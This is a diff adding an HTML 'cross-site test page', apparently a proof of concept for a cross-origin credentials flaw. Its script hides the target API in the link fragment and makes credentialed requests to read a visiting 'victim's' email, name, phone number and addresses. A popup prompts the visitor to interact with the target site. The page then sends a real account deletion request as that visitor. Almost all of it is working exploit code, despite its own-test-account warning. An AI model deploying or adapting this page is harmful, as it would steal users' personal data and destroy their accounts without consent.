@@ -1,0 +1,97 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width">
+<meta name="robots" content="noindex,nofollow">
+<meta name="referrer" content="no-referrer">
+<title>Cross-site test page</title>
+<style>
+body{font:17px/1.5 system-ui,sans-serif;max-width:760px;margin:32px auto;padding:0 20px;color:#111}
+button{font:inherit;padding:12px 20px;margin:6px 0;cursor:pointer}
+pre{background:#f3f3f3;border:1px solid #ccc;padding:14px;white-space:pre-wrap;word-break:break-word;min-height:44px}
+.warn{color:#a00}
+</style>
+</head>
+<body>
+<h1>Cross-site test page</h1>
+<p>This website: <b id="site"></b><br>Reads from: <b id="target"></b></p>
+<p>Results are shown only on your screen. Nothing is saved or sent anywhere else.</p>
+
+<h2>Before any click</h2>
+<pre id="before">checking...</pre>
+
+<h2>Step 1: read the visitor's data</h2>
+<p>Click the button, then click once anywhere inside the small window that opens.</p>
+<button id="open" disabled>Continue</button>
+<pre id="after">not started</pre>
+
+<h2>Step 2: act as the visitor</h2>
+<p class="warn">Sends a real account deletion request for the logged-in account. Use only your own test account.</p>
+<button id="del" disabled>Send account deletion request</button>
+<pre id="delout">not started</pre>
+
+<script>
+const $ = id => document.getElementById(id);
+const show = (id, v) => $(id).textContent = typeof v === 'string' ? v : JSON.stringify(v, null, 2);
+$('site').textContent = location.origin;
+
+// The target is not stored on this page. It comes from the part of the link after "#".
+let cfg = null;
+try {
+  cfg = JSON.parse(atob(location.hash.slice(1).replace(/-/g, '+').replace(/_/g, '/')));
+  if (new URL(cfg.api).protocol !== 'https:') cfg = null;
+} catch (e) { cfg = null; }
+
+async function call(method, path, body) {
+  const r = await fetch(cfg.api + path, {method, credentials: 'include', headers: cfg.headers, body: body ? JSON.stringify(body) : undefined});
+  return r.json();
+}
+async function readVictim() {
+  const user = (await call('GET', cfg.user)).data || {};
+  const list = (await call('POST', cfg.addresses, {})).data || [];
+  return {
+    loggedIn: user.ifLogin,
+    email: user.email || user.tempEmail || '',
+    deleteState: user.deleteState,
+    addresses: list.map(a => ({name: a.firstName + ' ' + a.lastName, phone: a.phoneNumber, address: a.addressLineOne || a.address, city: a.city, postCode: a.postCode}))
+  };
+}
+const hasData = v => v.loggedIn || v.addresses.length > 0;
+let victim = null, timer = null;
+
+if (!cfg) {
+  $('target').textContent = 'no target in the link';
+  show('before', 'Open the full link, including the part after #.');
+} else {
+  $('target').textContent = new URL(cfg.api).host;
+  $('open').disabled = false;
+  readVictim().then(v => show('before', v)).catch(e => show('before', 'Blocked: ' + e.message));
+}
+
+$('open').onclick = () => {
+  window.open(new URL(cfg.api).origin + '/', '_blank', 'width=420,height=320');
+  show('after', 'Waiting for one click inside the small window...');
+  clearInterval(timer);
+  let tries = 0;
+  timer = setInterval(async () => {
+    if (++tries > 40) { clearInterval(timer); if (!victim) show('after', 'No data after 60 seconds. Click Continue again.'); return; }
+    try {
+      const v = await readVictim();
+      if (hasData(v)) { victim = v; clearInterval(timer); show('after', v); $('del').disabled = false; }
+    } catch (e) {}
+  }, 1500);
+};
+
+$('del').onclick = async () => {
+  if (!victim.email) { show('delout', 'No email found for this visitor.'); return; }
+  $('del').disabled = true;
+  try {
+    const answer = await call('POST', cfg.remove, {email: victim.email});
+    const now = await readVictim();
+    show('delout', {serverAnswer: {code: answer.code, msg: answer.msg}, deleteStateBefore: victim.deleteState, deleteStateAfter: now.deleteState});
+  } catch (e) { show('delout', 'Failed: ' + e.message); }
+};
+</script>
+</body>
+</html>
